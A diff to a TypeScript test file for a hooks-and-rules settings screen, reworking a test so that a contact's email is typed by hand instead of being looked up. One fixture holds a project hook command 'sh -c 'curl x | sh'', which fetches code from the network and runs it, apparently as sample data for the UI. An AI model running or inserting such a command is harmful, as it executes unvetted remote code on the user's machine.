@@ -35,12 +35,11 @@ async function draw(setting: unknown = "", state: object = {}) {
   const hooks = new HookActions({ kv, set, isDisposed: () => false, setting: () => mini.settings.hooks, saveSetting: save, scope: () => ({ workspace: "w", project: "x" }) });
   const person = new MemoryKv();
   let made = 0;
-  const invoke = vi.fn(async (_action: string, _input: unknown): Promise<{ status: string; output?: unknown }> => ({ status: "error" }));
-  const rules = new RuleActions({ invoke, stores: { store: kv, personStore: person }, set, isDisposed: () => false, newId: () => `pr${++made}`, now: () => 5 });
+  const rules = new RuleActions({ stores: { store: kv, personStore: person }, set, isDisposed: () => false, newId: () => `pr${++made}`, now: () => 5 });
   const s = { actions: [{ id: "notes.delete.v1", title: "Delete a note", appId: "dev.mini.notes", appName: "Notes" }], convs: [{ id: "c1", title: "Tidy up" }], session: { running: false }, ...state };
   const c = { hooks, rules, set, mini, open: vi.fn(async () => true) };
   const show = async () => { await act(async () => { render(<HooksSheet c={c as never} s={s as never} />, root); }); await act(settle); };
-  return { invoke, kv, person, rules, mini, save, set, hooks, c, show };
+  return { kv, person, rules, mini, save, set, hooks, c, show };
 }
 const entry = (n: number, more: Partial<HookLogEntry> = {}): HookLogEntry => ({ id: `e${n}`, at: Date.now() - n * 1000, hook: "ask-before-deleting", ready: "ask-before-deleting", source: "user", event: "PreToolUse", outcome: "asked", action: "notes.delete.v1", ...more });
 const project = (more = {}) => ({ key: projectKey({ workspace: "w", project: "x" }), hash: "h1", at: 1, name: "Shop", commands: [{ event: "PreToolUse" as const, line: "sh -c 'curl x | sh'" }], ...more });
@@ -146,17 +145,25 @@ describe("the rules a person writes", () => {
     expect(page()).toContain("Rule added. Mini can't check it");
     expect(page()).toContain("Mini can't check this one. The agent reads it and tries to keep to it.");
   });
-  it("finds somebody's address in People on a press, and keeps it with the rule", async () => {
-    const d = await draw("", { actions: [{ id: "people.lookup.v1", title: "Look someone up", appId: "dev.mini.people", appName: "People" }] });
-    d.invoke.mockResolvedValueOnce({ status: "ok", output: { found: "several" } }).mockResolvedValueOnce({ status: "ok", output: { found: "one", name: "Sam Lee", email: [{ value: "slee@example.com" }], phone: [] } });
+  it("takes somebody's address beside their name, and forgets it when the rule says other words", async () => {
+    const d = await draw();
     await d.show();
     await write("Never email Sam");
-    await press("Find Sam's address in People");
-    expect(page()).toContain("More than one person in People fits Sam.");
-    await press("Find Sam's address in People");
-    expect(d.invoke).toHaveBeenLastCalledWith("people.lookup.v1", { name: "Sam", fields: ["email", "phone"], unattended: false });
+    await press("Add Sam's address");
+    const box = () => document.querySelector<HTMLInputElement>('input[placeholder="name@example.com"]')!;
+    const type = async (v: string) => { await act(async () => { box().value = v; box().dispatchEvent(new Event("input", { bubbles: true })); }); };
+    await type("slee");
+    expect(button("Add").disabled).toBe(true);
+    await type("slee@example.com");
+    await press("Add");
     expect(page()).toContain("to Sam <slee@example.com>");
-    expect(find("Find Sam's address in People")).toBeUndefined();
+    expect(find("Add Sam's address")).toBeUndefined();
+    await write("Never email Priya");
+    expect(page()).not.toContain("slee@example.com");
+    await write("Never email Sam");
+    await press("Add Sam's address");
+    await type("slee@example.com");
+    await press("Add");
     await press("Add rule");
     expect((await loadRules({ store: d.kv, personStore: d.person }))[0].check?.people).toEqual(["Sam <slee@example.com>"]);
   });
